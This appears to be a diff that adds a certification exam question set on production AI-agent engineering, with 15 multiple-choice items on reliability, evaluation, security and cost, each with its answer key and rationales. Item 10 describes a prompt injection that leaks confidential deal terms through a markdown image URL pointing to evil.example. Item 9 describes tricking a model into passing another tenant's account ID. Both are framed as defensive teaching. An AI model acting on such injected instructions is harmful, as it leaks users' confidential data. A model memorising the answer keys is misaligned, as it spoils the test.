@@ -1,0 +1,641 @@
+{
+  "cert": "CCDV-P",
+  "setNumber": 6,
+  "title": "Evening Drill 2: Complex Incidents, Fleet Scaling & Optimization",
+  "slot": "evening",
+  "day": 2,
+  "difficulty": "advanced",
+  "recommendedMinutes": 25,
+  "questions": [
+    {
+      "id": "CCDV-P-S06-01",
+      "cert": "CCDV-P",
+      "week": 5,
+      "day": 2,
+      "slot": "evening",
+      "setNumber": 6,
+      "difficulty": "advanced",
+      "domain": "Production Integration, Reliability, and Knowledge Grounding",
+      "topics": [
+        "MCP connection churn",
+        "HTTP keep-alive",
+        "pool exhaustion"
+      ],
+      "type": "single",
+      "selectCount": 1,
+      "prompt": "Under load of 600 RPS, your agent orchestrator opens a brand-new MCP stdio/HTTP connection and runs `tools/list` on every single user turn. Latency jumps from 180 ms to 3.4 s and servers hit `EMFILE: too many open files`. What production fix resolves both bottlenecks?",
+      "options": [
+        "Raise OS `ulimit -n` to 1,000,000 without closing idle connections so every turn continues spawning dedicated MCP subprocesses.",
+        "Add a 250 ms sleep before every `tools/list` call so incoming connection bursts spread slightly more smoothly across cores.",
+        "Use persistent pooled MCP connections with cached versioned tool manifests refreshed on change events or bounded TTLs.",
+        "Move the `tools/list` discovery call into an external client browser hook running once per page reload inside user sessions."
+      ],
+      "correctIndices": [
+        2
+      ],
+      "concept": "Per-turn MCP connection spawning and `tools/list` discovery introduce massive overhead and descriptor exhaustion; pool connections and cache versioned manifests.",
+      "missingCheck": "Confirm MCP client pools reuse connections and avoid repeating `tools/list` on every hot-path turn.",
+      "optionRationales": [
+        "Incorrect: Raising file-descriptor limits delays exhaustion but leaves wasteful connection handshakes and `tools/list` latency intact.",
+        "Incorrect: Adding sleeps increases every turn's latency directly and causes more queued requests waiting on descriptors.",
+        "Correct: Pooled persistent sessions plus cached versioned tool manifests eliminate churn, descriptor leaks, and discovery lag.",
+        "Incorrect: Exposing internal MCP discovery directly to user browsers widens attack surface and breaks backend pooling."
+      ],
+      "keyPoints": [
+        "connection pooling",
+        "manifest caching",
+        "EMFILE",
+        "MCP hot path"
+      ]
+    },
+    {
+      "id": "CCDV-P-S06-02",
+      "cert": "CCDV-P",
+      "week": 5,
+      "day": 2,
+      "slot": "evening",
+      "setNumber": 6,
+      "difficulty": "advanced",
+      "domain": "Production Integration, Reliability, and Knowledge Grounding",
+      "topics": [
+        "RAG conflict resolution",
+        "temporal grounding",
+        "authority ranking"
+      ],
+      "type": "multi",
+      "selectCount": 2,
+      "prompt": "A pharmaceutical compliance assistant retrieves two valid chunks from the corpus: a 2023 internal SOP PDF and a 2026 superseded-revision addendum. Because the older PDF has higher lexical overlap, the model quotes revoked dosing limits. Which TWO grounding controls prevent obsolete authority errors? (Select TWO.)",
+      "options": [
+        "Force the model to answer exclusively from the first retrieved chunk so conflicting addenda never appear in context together.",
+        "Boost/filter retrieval by document status (`active` vs `deprecated`), authority tier, and effective date metadata at query time.",
+        "Lower `top_k` from 10 down to 1 so the vector engine stops surfacing newer policy addenda alongside older SOP files.",
+        "Append a static prompt line claiming all internal SOP PDFs created before 2024 are strictly shorter than 2026 addenda.",
+        "Include structured metadata (`effective_date`, `doc_status`, `source_authority`) alongside each chunk and verify conflicts explicitly."
+      ],
+      "correctIndices": [
+        1,
+        4
+      ],
+      "concept": "In regulated RAG domains, semantic similarity alone cannot resolve authority; combine metadata status/date filtering with explicit provenance tags for conflict resolution.",
+      "missingCheck": "Verify deprecated documents are filtered out and effective dates remain attached to active chunks.",
+      "optionRationales": [
+        "Incorrect: Blindly keeping only rank-1 locks in the obsolete 2023 SOP whenever lexical overlap outranks the newer addendum.",
+        "Correct: Query-time filtering and ranking on `doc_status`, authority tier, and effective date prevent revoked SOPs from winning.",
+        "Incorrect: Shrinking `top_k` to 1 eliminates the newer addendum altogether and increases silent stale-answer errors.",
+        "Incorrect: Document length has no relationship to regulatory validity or effective publication dates.",
+        "Correct: Explicit date/authority metadata lets both automated verifiers and the model surface genuine policy conflicts safely."
+      ],
+      "keyPoints": [
+        "doc_status filter",
+        "effective_date",
+        "authority tier",
+        "conflict metadata"
+      ]
+    },
+    {
+      "id": "CCDV-P-S06-03",
+      "cert": "CCDV-P",
+      "week": 5,
+      "day": 2,
+      "slot": "evening",
+      "setNumber": 6,
+      "difficulty": "advanced",
+      "domain": "Production Integration, Reliability, and Knowledge Grounding",
+      "topics": [
+        "bulkhead isolation",
+        "tenant QoS",
+        "queue separation"
+      ],
+      "type": "single",
+      "selectCount": 1,
+      "prompt": "One enterprise customer uploads 5,000 PDF contracts into your async ingestion/agent pipeline simultaneously. Their burst fills the shared Celery worker pool for 45 minutes, stalling interactive single-document chats for all 399 other tenants. What architectural pattern eliminates this cross-tenant outage?",
+      "options": [
+        "Apply bulkhead isolation with separate interactive vs. bulk queues, per-tenant concurrency quotas, and fair-share scheduling.",
+        "Disable PDF ingestion completely for enterprise tiers whenever total cluster CPU usage rises past 40% during business hours.",
+        "Raise the global worker timeout from 60 seconds to 30 minutes so bulk uploads never fail mid-processing during spikes.",
+        "Merge interactive chats and bulk PDF jobs into one larger FIFO queue so every uploaded contract finishes strictly in order."
+      ],
+      "correctIndices": [
+        0
+      ],
+      "concept": "Bulkhead isolation separates interactive low-latency traffic from bulk asynchronous jobs and enforces per-tenant fairness so one noisy neighbor cannot starve everyone else.",
+      "missingCheck": "Confirm bulk backlogs cannot borrow slots reserved for interactive tenant traffic.",
+      "optionRationales": [
+        "Correct: Bulkheads, split queues, and per-tenant fair-share caps guarantee interactive chat SLAs survive massive bulk bursts.",
+        "Incorrect: Globally killing enterprise ingestion punishes all 399 innocent tenants instead of throttling the noisy sender.",
+        "Incorrect: Longer worker timeouts prolong starvation of unrelated tenants whenever heavy PDFs occupy the shared pool.",
+        "Incorrect: A single FIFO queue lets the 5,000-PDF burst head-of-line block every single interactive chat behind it."
+      ],
+      "keyPoints": [
+        "bulkhead pattern",
+        "fair-share scheduling",
+        "interactive vs bulk",
+        "noisy neighbor"
+      ]
+    },
+    {
+      "id": "CCDV-P-S06-04",
+      "cert": "CCDV-P",
+      "week": 5,
+      "day": 2,
+      "slot": "evening",
+      "setNumber": 6,
+      "difficulty": "advanced",
+      "domain": "Advanced Agent Architecture and Orchestration",
+      "topics": [
+        "optimistic locking",
+        "concurrent writes",
+        "shared state"
+      ],
+      "type": "single",
+      "selectCount": 1,
+      "prompt": "Two parallel specialist agents read the same customer case record (`version=4`), add independent findings, and write back full JSON objects. Agent B commits 20 ms after Agent A and silently overwrites Agent A's findings (`lost update`). Which persistence pattern prevents silent clobbering?",
+      "options": [
+        "Store the shared case record in process-local Python dicts across pods so each agent owns a completely separate copy.",
+        "Run both agents back-to-back in a giant single prompt that emits one unstructured paragraph with no JSON schema keys.",
+        "Use append-only event records or optimistic concurrency control (`WHERE version = 4`) with conflict merge/retry logic.",
+        "Delay Agent B artificially with a 500 ms sleep before writing so Agent A always finishes saving its JSON state first."
+      ],
+      "correctIndices": [
+        2
+      ],
+      "concept": "Parallel agents mutating shared state suffer lost updates without optimistic concurrency checks (version/ETag) or conflict-free append-only event logs.",
+      "missingCheck": "Confirm concurrent writes fail loudly on stale version numbers or append independent events.",
+      "optionRationales": [
+        "Incorrect: Pod-local dictionaries diverge immediately and lose Agent A's findings from the persistent system of record.",
+        "Incorrect: Merging into one unstructured call loses parallelism and typed structure instead of solving concurrent state writes.",
+        "Correct: Optimistic locking with version checks or append-only events eliminates silent lost updates across parallel workers.",
+        "Incorrect: Fixed sleeps remain racy under variable LLM latency and still permit silent overwrites during slow turns."
+      ],
+      "keyPoints": [
+        "optimistic locking",
+        "ETag/version",
+        "append-only log",
+        "lost update"
+      ]
+    },
+    {
+      "id": "CCDV-P-S06-05",
+      "cert": "CCDV-P",
+      "week": 5,
+      "day": 2,
+      "slot": "evening",
+      "setNumber": 6,
+      "difficulty": "advanced",
+      "domain": "Advanced Agent Architecture and Orchestration",
+      "topics": [
+        "human escalation",
+        "circuit breaking",
+        "confidence routing"
+      ],
+      "type": "single",
+      "selectCount": 1,
+      "prompt": "Your autonomous claims-settlement agent settles payouts under $500 automatically. A subtle rule bug causes it to approve ambiguous claims when two tool outputs disagree. Which deterministic policy gate guarantees risky cases escalate to humans without trusting self-reported confidence?",
+      "options": [
+        "Switch the agent to temperature 1.0 so ambiguous tool outputs produce visibly varied wording that looks suspicious to users.",
+        "Keep auto-approving payouts under $500 immediately and run an email survey on Fridays asking adjusters to spot odd claims.",
+        "Ask Claude to append 'confidence: 99%' only when certain and auto-approve every payout where the string reads above 95%.",
+        "Require independent rule-engine checks on payout caps, tool-agreement consistency, and mandatory escalation on discrepancies."
+      ],
+      "correctIndices": [
+        3
+      ],
+      "concept": "LLM self-reported confidence is poorly calibrated; high-stakes automation requires deterministic policy rules, cross-source consistency checks, and hard escalation triggers.",
+      "missingCheck": "Ensure payout approval logic evaluates structured invariants outside the model's prose claims.",
+      "optionRationales": [
+        "Incorrect: Raising temperature adds noise and unpredictability rather than enforcing deterministic escalation boundaries.",
+        "Incorrect: Weekly retrospective surveys allow thousands of improper payouts before reviewers detect the defective rule path.",
+        "Incorrect: Verbalized confidence percentages are uncalibrated and frequently stay high even when tool data contradicts.",
+        "Correct: Deterministic rule engines enforce payout ceilings and force human escalation whenever tool evidence conflicts."
+      ],
+      "keyPoints": [
+        "deterministic policy gate",
+        "tool consistency",
+        "escalation trigger",
+        "uncalibrated confidence"
+      ]
+    },
+    {
+      "id": "CCDV-P-S06-06",
+      "cert": "CCDV-P",
+      "week": 5,
+      "day": 2,
+      "slot": "evening",
+      "setNumber": 6,
+      "difficulty": "advanced",
+      "domain": "Observability and Production Monitoring",
+      "topics": [
+        "synthetic canaries",
+        "black-box probing",
+        "SLOs"
+      ],
+      "type": "multi",
+      "selectCount": 2,
+      "prompt": "Traffic drops sharply every Sunday between 02:00 and 06:00 UTC, leaving insufficient real user requests to trigger SLO error-budget alerts if an overnight deployment breaks RAG retrieval. Which TWO monitoring additions close that blind spot? (Select TWO.)",
+      "options": [
+        "Disable Sunday overnight SLO alerts entirely because low weekend traffic produces noisy false-positive error ratios.",
+        "Run scheduled synthetic canary probes executing realistic end-to-end tool/RAG/LLM journeys continuously on fixed intervals.",
+        "Multiply Sunday error counts artificially by 50x inside Grafana panels without sending any real end-to-end test traffic.",
+        "Send synthetic probes solely to the `/healthz` static HTTP 200 endpoint so probes consume zero vector-DB or LLM tokens.",
+        "Assert expected structured schema fields, citation IDs, and latency budgets inside the canary probes and alert on consecutive fails."
+      ],
+      "correctIndices": [
+        1,
+        4
+      ],
+      "concept": "Low-traffic windows blind passive traffic-based SLOs; end-to-end synthetic canary probes validate retrieval, tools, schemas, and inference around the clock.",
+      "missingCheck": "Confirm synthetic probes validate semantic/structural invariants rather than shallow HTTP 200 pings.",
+      "optionRationales": [
+        "Incorrect: Silencing weekend alerts guarantees Sunday regressions linger undiscovered until Monday morning peak traffic.",
+        "Correct: Continuous synthetic journeys exercise the full RAG, MCP, and Claude pipeline even when live traffic is quiet.",
+        "Incorrect: Scaling zero real requests by 50x still produces zero failures when nobody is hitting the broken overnight path.",
+        "Incorrect: Static `/healthz` checks miss broken embeddings, expired credentials, and MCP schema mismatches completely.",
+        "Correct: Validating schemas, citations, and latency inside probes catches broken logic rather than just crashed processes."
+      ],
+      "keyPoints": [
+        "synthetic canary",
+        "low-traffic blind spot",
+        "schema assertions",
+        "end-to-end probe"
+      ]
+    },
+    {
+      "id": "CCDV-P-S06-07",
+      "cert": "CCDV-P",
+      "week": 5,
+      "day": 2,
+      "slot": "evening",
+      "setNumber": 6,
+      "difficulty": "advanced",
+      "domain": "Evaluation Engineering and Quality Assurance",
+      "topics": [
+        "statistical significance",
+        "A/B testing",
+        "sample size"
+      ],
+      "type": "single",
+      "selectCount": 1,
+      "prompt": "An engineer proposes shipping a major RAG prompt overhaul after an online A/B test on 80 conversations per arm shows resolution rate rising from 71.2% to 75.0%. How should a staff engineer evaluate this launch decision?",
+      "options": [
+        "Compute required sample size/confidence intervals; 80 chats per arm is vastly underpowered and cannot distinguish noise from lift.",
+        "Extend the test by duplicating those same 80 historical logs ten times to force a statistically significant p-value fast.",
+        "Stop measuring resolution rate and ship strictly if the new prompt uses fewer punctuation marks inside final user answers.",
+        "Approve immediate 100% rollout because a 3.8-percentage-point lift on 160 total chats proves strong business upside."
+      ],
+      "correctIndices": [
+        0
+      ],
+      "concept": "Online A/B tests require proper statistical power analysis and guardrail metrics; small sample sizes routinely produce misleading swings due to chance.",
+      "missingCheck": "Check confidence interval width, power calculation, and secondary latency/cost guardrail metrics.",
+      "optionRationales": [
+        "Correct: Running a powered sample size and inspecting confidence intervals prevents shipping regressions disguised as lift.",
+        "Incorrect: Duplicating existing records violates independence and artificially fabricates false statistical significance.",
+        "Incorrect: Punctuation count has zero validity as a metric for customer resolution quality or safety.",
+        "Incorrect: With n=80 per arm, the standard error exceeds ~7%, meaning a 3.8-point difference is well within random noise."
+      ],
+      "keyPoints": [
+        "statistical power",
+        "confidence interval",
+        "underpowered A/B",
+        "sample size"
+      ]
+    },
+    {
+      "id": "CCDV-P-S06-08",
+      "cert": "CCDV-P",
+      "week": 5,
+      "day": 2,
+      "slot": "evening",
+      "setNumber": 6,
+      "difficulty": "advanced",
+      "domain": "Evaluation Engineering and Quality Assurance",
+      "topics": [
+        "trajectory evals",
+        "tool call correctness",
+        "side-effect checks"
+      ],
+      "type": "single",
+      "selectCount": 1,
+      "prompt": "Your banking assistant's final text replies look polite and accurate in evals, yet post-launch audits reveal it occasionally updates the wrong customer preference row or calls a costly billing lookup three redundant times before answering. Which eval upgrade catches this pre-release?",
+      "options": [
+        "Double the number of formatting rubric checks verifying that responses always include numbered bullet lists and headings.",
+        "Run a second LLM-as-a-judge reading only the final user-visible markdown reply to double-check grammar and politeness.",
+        "Grade full execution trajectories—final sandbox state diffs, required tool-arg assertions, disallowed calls, and step budgets.",
+        "Remove tool-call trace recording from the eval runner so grading focuses exclusively on pure natural-language outcomes."
+      ],
+      "correctIndices": [
+        2
+      ],
+      "concept": "Outcome-only text grading misses silent side-effect errors and inefficient tool loops; trajectory evaluations verify final state, tool arguments, and step budgets.",
+      "missingCheck": "Confirm sandbox evals assert actual database state mutations and tool-call constraints.",
+      "optionRationales": [
+        "Incorrect: Formatting rubrics ignore backend tool arguments, customer IDs, and wasted multi-step call counts completely.",
+        "Incorrect: Polishing final prose checks cannot detect silent wrong database mutations or redundant expensive API lookups.",
+        "Correct: Trajectory and state-diff grading catch wrong row updates, unnecessary redundant calls, and violated tool invariants.",
+        "Incorrect: Stripping tool traces blinds the eval suite to the exact execution flaws occurring before final text synthesis."
+      ],
+      "keyPoints": [
+        "trajectory eval",
+        "state diff",
+        "tool-arg assertions",
+        "step budget"
+      ]
+    },
+    {
+      "id": "CCDV-P-S06-09",
+      "cert": "CCDV-P",
+      "week": 5,
+      "day": 2,
+      "slot": "evening",
+      "setNumber": 6,
+      "difficulty": "advanced",
+      "domain": "Runtime Guardrails and Production Security",
+      "topics": [
+        "tenant key isolation",
+        "confused deputy",
+        "OAuth delegation"
+      ],
+      "type": "single",
+      "selectCount": 1,
+      "prompt": "Your multi-tenant CRM agent executes actions using a single backend service account with access to every customer's records, trusting the `account_id` integer parameter that Claude passes in tool arguments. A pentester tricks Claude into supplying another tenant's `account_id`. What vulnerability is this and what is the fix?",
+      "options": [
+        "It is a confused-deputy authorization flaw; bind tool execution to the caller's server-verified OAuth/JWT tenant context.",
+        "It is a prompt verbosity issue; instruct Claude strongly inside the system prompt never to modify caller account IDs.",
+        "It is a tokenization artifact; cast `account_id` from integer to UUID string format inside the model tool JSON description.",
+        "It is a latency bottleneck; cache all CRM records globally in Redis so queries skip passing `account_id` parameters."
+      ],
+      "correctIndices": [
+        0
+      ],
+      "concept": "Models must never be trusted as the authorization boundary for tenant IDs; inject authenticated caller identity server-side outside model-editable tool args.",
+      "missingCheck": "Ensure tenant/user authorization scopes come strictly from verified session tokens, never LLM arguments.",
+      "optionRationales": [
+        "Correct: Server-bound OAuth/JWT identity prevents the confused-deputy bypass regardless of manipulated model tool arguments.",
+        "Incorrect: Prompt instructions cannot enforce tenant access boundaries when adversarial inputs manipulate tool parameters.",
+        "Incorrect: Changing ID format only slows guessing slightly while leaving unauthorized cross-tenant access structurally open.",
+        "Incorrect: Caching all CRM records globally in Redis worsens cross-tenant exposure instead of enforcing authorization."
+      ],
+      "keyPoints": [
+        "confused deputy",
+        "server-verified identity",
+        "tenant binding",
+        "never trust LLM args"
+      ]
+    },
+    {
+      "id": "CCDV-P-S06-10",
+      "cert": "CCDV-P",
+      "week": 5,
+      "day": 2,
+      "slot": "evening",
+      "setNumber": 6,
+      "difficulty": "advanced",
+      "domain": "Runtime Guardrails and Production Security",
+      "topics": [
+        "data exfiltration",
+        "DLP",
+        "egress controls"
+      ],
+      "type": "multi",
+      "selectCount": 3,
+      "prompt": "An internal legal research agent accesses privileged M&A contracts and has a markdown-rendering UI plus external web-search MCP tools. Security models a sneaky exfiltration path where an injected doc tells Claude to embed sensitive deal terms inside an external search query or markdown image URL `https://evil.example/x.png?d=...`. Which THREE hard controls break this exfiltration chain? (Select THREE.)",
+      "options": [
+        "Disable or strictly proxy outbound image loads via CSP `img-src 'self'` so rendered markdown cannot ping attacker domains.",
+        "Strip/screen outbound tool query arguments with deterministic DLP/secret checks and require confirmation before external egress.",
+        "Ask Claude in `CLAUDE.md` never to generate markdown image links containing query strings longer than fifteen characters.",
+        "Enforce a strict information-flow rule preventing sessions that read confidential M&A docs from calling external search tools.",
+        "Allow unrestricted external search queries whenever the tool call originates from a second delegated subagent context.",
+        "Switch the agent from streaming SSE to non-streaming JSON responses so users see the leaked markdown URL slightly later."
+      ],
+      "correctIndices": [
+        0,
+        1,
+        3
+      ],
+      "concept": "Preventing indirect exfiltration requires breaking side channels—strict CSP blocking external image beacons, outbound DLP/approval checks, and taint-based egress separation.",
+      "missingCheck": "Verify tainted sessions holding sensitive docs cannot transmit unscreened strings externally.",
+      "optionRationales": [
+        "Correct: CSP `img-src 'self'` closes markdown image-beacon exfiltration deterministically in the browser.",
+        "Correct: Deterministic DLP screening and confirmation gates inspect outbound queries before sensitive text leaves the trust zone.",
+        "Incorrect: Soft rules in `CLAUDE.md` are routinely bypassed by indirect injection and still permit short chunked leaks.",
+        "Correct: Taint separation (no external search after reading confidential M&A files) eliminates the exfiltration channel entirely.",
+        "Incorrect: Delegating tainted confidential context to a subagent bypasses naive checks unless taint labels propagate too.",
+        "Incorrect: Disabling SSE streaming changes transport buffering only and does not stop URL beacon or search-query leaks."
+      ],
+      "keyPoints": [
+        "CSP img-src",
+        "DLP egress filter",
+        "taint separation",
+        "side-channel leak"
+      ]
+    },
+    {
+      "id": "CCDV-P-S06-11",
+      "cert": "CCDV-P",
+      "week": 5,
+      "day": 2,
+      "slot": "evening",
+      "setNumber": 6,
+      "difficulty": "advanced",
+      "domain": "Advanced Debugging and Incident Response",
+      "topics": [
+        "cost spike forensics",
+        "thinking tokens",
+        "retry storm"
+      ],
+      "type": "single",
+      "selectCount": 1,
+      "prompt": "Hourly API spend spikes 6x from $120/hr to $720/hr between 09:10 and 09:40 UTC while end-user request count stays flat at 1,000 req/min. Which ordered trace inspection isolates the exact spend multiplier fastest?",
+      "options": [
+        "Ask customer support whether user complaints rose during the 30-minute spike before inspecting any token-usage telemetry.",
+        "Slice spend per request by token class (`input`, `cache_write`, `cache_read`, `thinking`, `output`), retry count, and model ID.",
+        "Restart every production pod immediately before pulling metrics so in-flight traces disappear and hourly spend cools briefly.",
+        "Check frontend CDN cache-hit headers and browser CSS asset sizes to confirm whether static bundles doubled overnight."
+      ],
+      "correctIndices": [
+        1
+      ],
+      "concept": "When flat RPS drives a sudden 6x spend spike, decomposing cost per request by token class, cache state, retry multiplier, and model tier pinpoints the root cause immediately.",
+      "missingCheck": "Compare cache miss spikes, retry counts, thinking tokens, and loop turn counts against the prior baseline.",
+      "optionRationales": [
+        "Incorrect: Waiting on user complaints delays diagnosis dramatically when flat RPS users may see no visible error message.",
+        "Correct: Breaking per-request spend by token class, retries, and model ID immediately separates cache misses, loops, or tier flips.",
+        "Incorrect: Restarting pods blindly without metrics masks the root cause briefly and may drop legitimate live customer streams.",
+        "Incorrect: Frontend CDN CSS sizes have zero relationship to backend Anthropic Messages API per-token spend spikes."
+      ],
+      "keyPoints": [
+        "token class breakdown",
+        "cache_write spike",
+        "retry multiplier",
+        "spend forensics"
+      ]
+    },
+    {
+      "id": "CCDV-P-S06-12",
+      "cert": "CCDV-P",
+      "week": 5,
+      "day": 2,
+      "slot": "evening",
+      "setNumber": 6,
+      "difficulty": "advanced",
+      "domain": "Advanced Debugging and Incident Response",
+      "topics": [
+        "deterministic replay",
+        "recording cassettes",
+        "tool mocking"
+      ],
+      "type": "single",
+      "selectCount": 1,
+      "prompt": "Engineers try to reproduce a rare production agent bug where a multi-tool chain gave contradictory billing advice after five tool calls. Re-running against live APIs fails to reproduce it because customer account balances changed since morning. What debugging infrastructure enables reliable replay?",
+      "options": [
+        "Set `max_tokens` to 200 during reproduction runs so the agent generates shorter billing replies that finish more predictably.",
+        "Take live production backups of the entire financial database onto developer laptops whenever a billing bug ticket arrives.",
+        "Disable all external billing MCP tools during testing and rely on engineers typing guessed JSON responses manually in bash.",
+        "Store immutable redacted tool-response snapshots and exact model/prompt config per trace so bugs replay deterministically offline."
+      ],
+      "correctIndices": [
+        3
+      ],
+      "concept": "Deterministic trace replay freezes exact redacted inputs, tool responses, prompt revisions, and model IDs so intermittent live bugs reproduce reliably in CI.",
+      "missingCheck": "Confirm recorded trace cassettes scrub PII/secrets while preserving structural edge cases.",
+      "optionRationales": [
+        "Incorrect: Capping `max_tokens` truncates reasoning and fails to restore the morning account state that triggered the bug.",
+        "Incorrect: Copying full production financial databases to laptops creates severe privacy and compliance violations.",
+        "Incorrect: Hand-typing guessed JSON omits subtle null fields, formatting quirks, or ordering bugs that caused the real defect.",
+        "Correct: Redacted recorded tool cassettes paired with pinned prompts and model snapshots turn flaky bugs into repeatable tests."
+      ],
+      "keyPoints": [
+        "trace replay",
+        "tool cassettes",
+        "redacted snapshots",
+        "reproducibility"
+      ]
+    },
+    {
+      "id": "CCDV-P-S06-13",
+      "cert": "CCDV-P",
+      "week": 5,
+      "day": 2,
+      "slot": "evening",
+      "setNumber": 6,
+      "difficulty": "advanced",
+      "domain": "Agent Fleet Operations for Software Delivery",
+      "topics": [
+        "multi-repo rollout",
+        "kill switch",
+        "canary repo"
+      ],
+      "type": "single",
+      "selectCount": 1,
+      "prompt": "You plan to roll out an updated automated PR-remediation agent policy across 180 microservices in your engineering org. Past rollouts caused noisy mass PR spam when a rule mis-fired across legacy repos. Which fleet rollout pattern minimizes disruption?",
+      "options": [
+        "Enable the new policy simultaneously across all 180 repositories on Monday morning with auto-merge turned on globally.",
+        "Stage rollout via opt-in canary repos -> 10% -> 50% -> 100%, enforcing PR-rate caps, acceptance metrics, and a global kill switch.",
+        "Disable pull-request labels and audit attribution tags so developers cannot tell which agent version authored noisy patches.",
+        "Skip staged rollout entirely and rely on an all-hands chat announcement telling teams to mute GitHub bot notifications."
+      ],
+      "correctIndices": [
+        1
+      ],
+      "concept": "Fleet-wide coding-agent changes are production rollouts too: canary repos, acceptance-rate gates, PR-rate caps, and a central kill switch stop org-wide spam.",
+      "missingCheck": "Monitor PR accept/revert rates and CI pass rates per wave before expanding to more repos.",
+      "optionRationales": [
+        "Incorrect: Instant global enablement with auto-merge multiplies a single defective rule across all 180 production services.",
+        "Correct: Ringed repo rollouts gated by acceptance/CI metrics plus a global kill switch contain noisy misfires rapidly.",
+        "Incorrect: Stripping attribution makes it impossible to identify, pause, or revert misbehaving agent policy versions.",
+        "Incorrect: Telling engineers to mute notifications blinds teams to genuine security alerts and broken CI checks."
+      ],
+      "keyPoints": [
+        "ringed rollout",
+        "canary repos",
+        "acceptance rate",
+        "global kill switch"
+      ]
+    },
+    {
+      "id": "CCDV-P-S06-14",
+      "cert": "CCDV-P",
+      "week": 5,
+      "day": 2,
+      "slot": "evening",
+      "setNumber": 6,
+      "difficulty": "advanced",
+      "domain": "Agent Fleet Operations for Software Delivery",
+      "topics": [
+        "eval-driven fleet ops",
+        "token ROI",
+        "task routing"
+      ],
+      "type": "multi",
+      "selectCount": 2,
+      "prompt": "Leadership asks whether your 30-agent software-delivery fleet delivers positive engineering ROI across bug fixes, migrations, and PR reviews. Today you only track 'number of agent runs executed per week'. Which TWO operational metrics measure true delivery value and health? (Select TWO.)",
+      "options": [
+        "Count of daily Slack emoji reactions left underneath automated bot summaries during weekly sprint retrospectives.",
+        "Total lines of code added by autonomous agents each sprint, rewarding agents that produce larger pull requests faster.",
+        "Cost and wall-clock time per *merged accepted PR* segmented by task class, compared against manual engineering baselines.",
+        "First-pass CI green rate and human PR merge-without-major-rework rate paired with post-merge revert/incident frequency.",
+        "Total raw API token expenditure divided evenly across developer headcount regardless of which repositories benefited."
+      ],
+      "correctIndices": [
+        2,
+        3
+      ],
+      "concept": "Vanity activity counts hide wasteful churn; real fleet ROI combines quality outcomes (merge/revert rates, CI pass) with unit economics (cost per merged PR).",
+      "missingCheck": "Verify metrics penalize churn, rejected PRs, and post-merge regressions rather than rewarding raw volume.",
+      "optionRationales": [
+        "Incorrect: Emoji reactions are uncalibrated vanity signals that cannot guide fleet capacity or model-tier investments.",
+        "Incorrect: Lines of code and giant PRs incentivize bloated diffs and increase review burden rather than engineering value.",
+        "Correct: Cost and lead time per merged accepted PR segmented by task class directly quantifies net fleet ROI.",
+        "Correct: First-pass CI success, clean merge rate, and post-merge revert tracking measure trustworthy delivery quality.",
+        "Incorrect: Headcount-averaged token cost ignores whether agents actually saved time or generated rejected PR noise."
+      ],
+      "keyPoints": [
+        "cost per merged PR",
+        "first-pass CI",
+        "revert rate",
+        "acceptance rate"
+      ]
+    },
+    {
+      "id": "CCDV-P-S06-15",
+      "cert": "CCDV-P",
+      "week": 5,
+      "day": 2,
+      "slot": "evening",
+      "setNumber": 6,
+      "difficulty": "advanced",
+      "domain": "Cost and Latency Optimization at Scale",
+      "topics": [
+        "cascade routing",
+        "fallback escalation",
+        "verifier gate"
+      ],
+      "type": "single",
+      "selectCount": 1,
+      "prompt": "A document-extraction pipeline handles 75% clean standard invoices and 25% messy handwritten scans. Running `claude-opus-5-6` ($4/$20) on all 100% meets accuracy SLAs (98.5%) but exceeds budget by 3x. How can you cut spend dramatically without sacrificing the 98.5% SLA?",
+      "options": [
+        "Route all 100% of invoices including messy handwritten scans permanently to `claude-haiku-5-5` and waive the 98.5% SLA.",
+        "Use a cascade: extract first with `claude-haiku-5-5`, run deterministic schema/sum checks, escalate only failing docs to Opus.",
+        "Switch messy handwritten scans to `claude-sonnet-5-6` and standard invoices to `claude-fable-5-2` for uniform latency.",
+        "Run both `claude-haiku-5-5` and `claude-opus-5-6` in parallel on 100% of invoices and return whichever finishes first."
+      ],
+      "correctIndices": [
+        1
+      ],
+      "concept": "Verifier-gated cascades resolve the easy majority cheaply on `claude-haiku-5-5` while escalating only objectively failing/ambiguous inputs to `claude-opus-5-6`.",
+      "missingCheck": "Confirm the deterministic verifier reliably catches extraction errors before auto-accepting fast-tier output.",
+      "optionRationales": [
+        "Incorrect: Permanently skipping Opus drops handwritten accuracy sharply and breaches the required 98.5% SLA.",
+        "Correct: Fast-tier extraction plus deterministic checksum/schema gating escalates only the ~25% hard scans to Opus.",
+        "Incorrect: Running standard invoices on `claude-fable-5-2` inverts model tiering and explodes total spend dramatically.",
+        "Incorrect: Calling both models in parallel increases spend above Opus-only pricing because every invoice pays twice."
+      ],
+      "keyPoints": [
+        "verifier-gated cascade",
+        "Haiku to Opus",
+        "deterministic checks",
+        "SLA preservation"
+      ]
+    }
+  ]
+}
